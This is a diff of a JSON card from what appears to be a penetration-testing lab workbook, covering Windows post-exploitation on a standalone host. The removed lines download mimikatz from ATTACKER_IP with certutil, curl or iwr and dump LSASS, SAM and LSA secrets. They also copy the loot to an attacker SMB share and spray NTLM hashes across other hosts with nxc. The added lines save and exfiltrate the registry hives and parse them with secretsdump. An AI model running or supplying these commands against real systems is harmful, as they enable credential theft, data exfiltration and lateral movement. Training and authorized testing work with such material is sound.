@@ -18587,8 +18587,8 @@
  {
   "id": "v3-sa-postwin-standalone",
   "phase": "Standalone: Windows Post-Exploitation",
-  "title": "Admin on this host — proof, dump, loot, spray",
-  "description": "Pick how you are admin here - a credential from Kali, or a shell already on the box - and your shell. Proof first, then every credential store, then spray the hashes at the other boxes.",
+  "title": "Admin on a standalone box — proof, then move on",
+  "description": "Standalone box: proof is the whole point, plus one hive dump for the report. No sprays, no full LSASS - that is the AD card. One link step at the bottom sends you there if this box is actually part of an AD set.",
   "commands": [
    {
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
@@ -18628,7 +18628,7 @@
    }
   ],
   "kind": "check",
-  "objective": "You are local admin or SYSTEM on this box. Bank proof.txt, take every credential the host holds, check whether it is domain-joined or dual-homed, and spray what you found.",
+  "objective": "You are local admin or SYSTEM on this standalone box. Screenshot proof.txt, grab the local SAM for the report, note any second NIC, and move on. The full dump-spray-pivot flow lives on the AD Set card - this one stays short.",
   "env": "either",
   "prereqs": [
    {
@@ -18649,23 +18649,15 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Flag captured, every store dumped, hashes sprayed and you know whether this host pivots or is domain-joined. Record it in Evidence, then the next box."
+    "when": "proof.txt screenshotted and the local SAM dumped - record the Evidence and move on; if there is a second NIC, run the pivot card next"
    },
    {
     "set": "done_none",
-    "when": "All stores dumped and nothing reusable came out, and the host is neither dual-homed nor domain-joined - COMPLETE. Next box."
-   },
-   {
-    "set": "working",
-    "when": "Still working through the stores. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "review",
-    "when": "You have the flag but not admin yet, so the credential stores are out of reach - come back after escalating."
+    "when": "proof.txt not where expected on a Windows box - search the whole drive before concluding"
    },
    {
     "set": "blocked",
-    "when": "Dumping is refused despite admin - Credential Guard or an AV is in the way. Note what is missing, and come back when you have it."
+    "when": "cannot save the hives (reg save says access denied) - run as SYSTEM via Potatoes first"
    }
   ],
   "alternatives": [
@@ -18735,296 +18727,81 @@
     "section": "PROOF"
    },
    {
-    "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP -outputfile dump",
-    "explanation": "SAM and LSA secrets in one remote pass - nothing on disk for AV · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
-    "section": "DUMP",
-    "route": "Creds only (from Kali)",
-    "env": "kali"
-   },
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth -M lsassy",
-    "explanation": "LSASS remotely: logged-on users' cleartext and hashes",
-    "section": "DUMP",
-    "route": "Creds only (from Kali)",
-    "fallback": true,
-    "useWhen": "you also want the LSASS logons without touching the box",
-    "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
-    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl and -OutFile is read as a user name (it prompts for a password)",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
-   },
-   {
-    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
-    "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true
-   },
-   {
-    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets exit > %TEMP%\\mk.txt\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
-    "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps",
-    "cmd": "cmd /c \"echo %TEMP%\"",
-    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
-   },
-   {
-    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/mk.txt",
-    "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps"
-   },
-   {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
-    "explanation": "No evil-winrm? Start impacket-smbserver s . -smb2support -username k -password k on Kali first, then copy mk.txt back over it",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd"
-   },
-   {
     "cmd": "",
     "step": true,
-    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
-    "route": "A shell on the box"
+    "explanation": "One SAM/SYSTEM/SECURITY dump for the report (and possible local-hash reuse on the lateral boxes). No full mimikatz LSASS here - that is on the AD card."
    },
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
-    "explanation": "Save the three hives - nothing for AV to catch",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam /y & reg save HKLM\\SYSTEM %TEMP%\\sys /y & reg save HKLM\\SECURITY %TEMP%\\sec /y\"",
+    "explanation": "Save the three hives to your own Temp (SAM gives local NTLMs, SECURITY LSA secrets - autologon passwords, service account passwords - and DCC2 cached-domain hashes). SAM save works for admin; SECURITY needs SYSTEM.",
+    "section": "DUMP"
+   },
+   {
+    "cmd": "cmd /c \"if exist %TEMP%\\sam (echo OK) else (echo MISSING)\"",
+    "explanation": "Confirm the hives landed. SAM is the small one (80 KB); SECURITY/SYSTEM are bigger.",
+    "section": "DUMP"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam sam",
+    "explanation": "evil-winrm (forward slashes). Run the same line for sys and sec.",
     "section": "DUMP",
     "route": "A shell on the box",
     "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
+    "useWhen": "you are in evil-winrm"
    },
    {
-    "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "cmd": "cmd /c \"copy %TEMP%\\sam \\\\tsclient\\evil\\sam & copy %TEMP%\\sys \\\\tsclient\\evil\\sys & copy %TEMP%\\sec \\\\tsclient\\evil\\sec\"",
+    "explanation": "RDP: copy to ~/evil through the shared drive.",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd",
+    "route": "RDP session on the box",
     "fallback": true,
-    "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k & copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam & copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys & copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
-    "explanation": "On the box: copy the hives to that share",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true
-   },
-   {
-    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
-    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for %TEMP%\\sys and %TEMP%\\sec. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps",
-    "fallback": true
+    "useWhen": "you are on RDP"
    },
    {
     "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
-    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
+    "explanation": "On Kali, in ~/evil. Produces dump.sam (local NTLMs), dump.secrets (LSA secrets), dump.cached (DCC2). Keep these for the report.",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
     "env": "kali"
    },
    {
-    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\mimikatz.exe %TEMP%\\mk.exe\"",
-    "explanation": "On the box: mimikatz from the shared drive",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
-   },
-   {
-    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
-    "explanation": "curl.exe from cmd - -o, not -OutFile",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true
-   },
-   {
-    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true
-   },
-   {
-    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets exit > %TEMP%\\mk.txt\"",
-    "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "cmd /c \"copy %TEMP%\\mk.txt \\\\tsclient\\evil\\mk.txt\"",
-    "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
-    "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
-   },
-   {
-    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil sam sys sec\"",
-    "explanation": "Copy the hives back to ~/evil over the same shared drive",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true
-   },
-   {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
-    "explanation": "Kali, in ~/evil: parse the hives · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true,
-    "env": "kali"
-   },
-   {
-    "cmd": "",
-    "explanation": "More dump methods",
-    "step": true,
-    "links": [
-     [
-      "v3-ad-6b",
-      "Credential dumping from compromised hosts"
-     ],
-     [
-      "v3-adx-6",
-      "LSASS credential dump methods"
-     ],
-     [
-      "v3-adx-7",
-      "Mimikatz reference commands"
-     ]
-    ],
-    "section": "DUMP",
-    "fallback": true,
-    "useWhen": "none of the above gets you the hashes"
-   },
-   {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData & dir C:\\windows.old\\Windows\\System32\\config\\ 2>nul",
-    "explanation": "Saved credentials, every user's notes, configs, KeePass and unattend files, and old hives in windows.old - written-down passwords beat cracked ones",
-    "section": "LOOT",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.xml,*.kdbx,*.config -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName; Get-ChildItem C:\\windows.old\\Windows\\System32\\config -ErrorAction SilentlyContinue",
-    "explanation": "Saved credentials, every user's notes, configs, KeePass and unattend files, and old hives in windows.old - written-down passwords beat cracked ones",
-    "section": "LOOT",
-    "shell": "ps"
-   },
-   {
-    "cmd": "ipconfig /all & route print & netstat -ano | findstr LISTENING",
-    "explanation": "Does this host reach a subnet the last one did not? A second NIC is the pivot (Ligolo)",
-    "section": "NETWORK",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "ipconfig /all; route print; netstat -ano | findstr LISTENING",
-    "explanation": "Does this host reach a subnet the last one did not? A second NIC is the pivot (Ligolo)",
-    "section": "NETWORK",
-    "shell": "ps"
-   },
-   {
-    "cmd": "systeminfo | findstr /i \"Domain\"",
-    "explanation": "WORKGROUP: file the loot and move on. A real domain name: this box belongs to the AD set - set its Role in the workbook and spray as domain credentials",
+    "cmd": "cmd /c \"ipconfig /all & route print | findstr /i \\\"Network Destination\\\"\"",
+    "explanation": "Any second NIC or route to a subnet your scan could not see = pivot territory. If none, you are done on this box.",
     "section": "NETWORK"
    },
    {
     "cmd": "",
-    "explanation": "Second NIC? → Pivot (Ligolo-ng)",
     "step": true,
+    "section": "NEXT",
+    "explanation": "On an AD set box? Use 3 High user (full LSASS dump with mimikatz, lsadump::cache for DCC2, spray every hash across the subnet, pivot).",
     "links": [
      [
-      "v3-pivot-0",
-      "Ligolo-ng"
+      "v3-sa-postwin",
+      "3 High user - full dump, spray, pivot"
      ]
-    ],
-    "section": "NETWORK"
-   },
-   {
-    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -H '<NTHASH>' --spray",
-    "explanation": "Password reuse on the other standalones: every local hash against the other standalone boxes - nxc_plus runs the local pass itself. File each hit in Loot",
-    "section": "SPRAY",
-    "env": "kali"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
-    "explanation": "Plain nxc, same spray",
-    "section": "SPRAY",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "nxc_plus is missing or errors"
+    ]
    }
   ],
   "seeAlso": [
    {
-    "id": "v8-ref-openbox",
-    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
-   },
-   {
     "id": "v3-sa-postwin",
-    "title": "Windows post-exploit — dump creds, check domain, pivot",
-    "why": "the AD version, which also checks domain membership"
+    "title": "Admin on this host — proof, dump, loot, spray",
+    "why": "AD Set version: full dumping, spraying and pivoting. Use this on a domain-joined box."
    },
    {
-    "id": "v3-wpe-9",
-    "title": "SAM/SYSTEM dump methods (multiple techniques)",
-    "why": "the hives and what secretsdump does with them"
+    "id": "v8-sa-proof-win",
+    "title": "Capture proof flags",
+    "why": "If the flag search returned nothing, dig there"
    },
    {
-    "id": "v3-adx-7",
-    "title": "Mimikatz reference commands",
-    "why": "every mimikatz module in one place, with the syntax"
+    "id": "v8-ref-openbox",
+    "title": "Open it wide",
+    "why": "Stable RDP/WinRM back-channel while you dump"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng - the pivot to reach for first",
+    "why": "If NETWORK shows a second NIC"
    }
   ],
   "workflow": true,
